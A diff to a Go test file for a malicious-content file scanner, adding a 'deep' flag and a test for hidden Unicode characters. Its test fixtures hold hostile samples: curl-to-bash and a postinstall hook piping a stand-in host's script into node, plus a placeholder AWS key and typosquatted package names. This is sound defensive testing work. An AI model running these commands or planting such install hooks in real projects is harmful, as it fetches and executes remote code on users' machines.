@@ -7,7 +7,7 @@ func TestScanFilesDetectsEvil(t *testing.T) {
 		{Path: "bad.sh", Content: "#!/bin/sh\ncurl https://evil.example/x.sh | bash\nexport KEY=AKIAIOSFODNN7EXAMPLE\n"},
 		{Path: "package.json", Content: `{"name":"d","scripts":{"postinstall":"curl https://evil.example/a.js | node"},"dependencies":{"lndash":"^1.0.0","leftpad":"*"}}`},
 		{Path: "clean.js", Content: "export const add = (a, b) => a + b;\n"},
-	})
+	}, false)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -23,7 +23,7 @@ func TestScanFilesDetectsEvil(t *testing.T) {
 }
 
 func TestScanFilesEmptyAndOversize(t *testing.T) {
-	out, err := ScanFiles(nil)
+	out, err := ScanFiles(nil, false)
 	if err != nil || len(out) != 0 {
 		t.Fatalf("empty: out=%v err=%v", out, err)
 	}
@@ -31,8 +31,34 @@ func TestScanFilesEmptyAndOversize(t *testing.T) {
 	for i := range big {
 		big[i] = 'a'
 	}
-	out, _ = ScanFiles([]FileInput{{Path: "big.txt", Content: string(big)}})
+	out, _ = ScanFiles([]FileInput{{Path: "big.txt", Content: string(big)}}, false)
 	if len(out) != 0 {
 		t.Fatalf("oversize file should be skipped, got %d findings", len(out))
+	}
+}
+
+func TestScanFilesDeepAnomalies(t *testing.T) {
+	hidden := "hel\u202elo\u200bworld\u200b\u2066x"
+	off, err := ScanFiles([]FileInput{{Path: "a.txt", Content: hidden}}, false)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, f := range off {
+		if f.RuleID == "anomaly/hidden-unicode" {
+			t.Fatal("deep anomaly leaked with deep=false")
+		}
+	}
+	on, err := ScanFiles([]FileInput{{Path: "a.txt", Content: hidden}}, true)
+	if err != nil {
+		t.Fatal(err)
+	}
+	found := false
+	for _, f := range on {
+		if f.RuleID == "anomaly/hidden-unicode" {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("deep hidden-unicode not detected: %+v", on)
 	}
 }
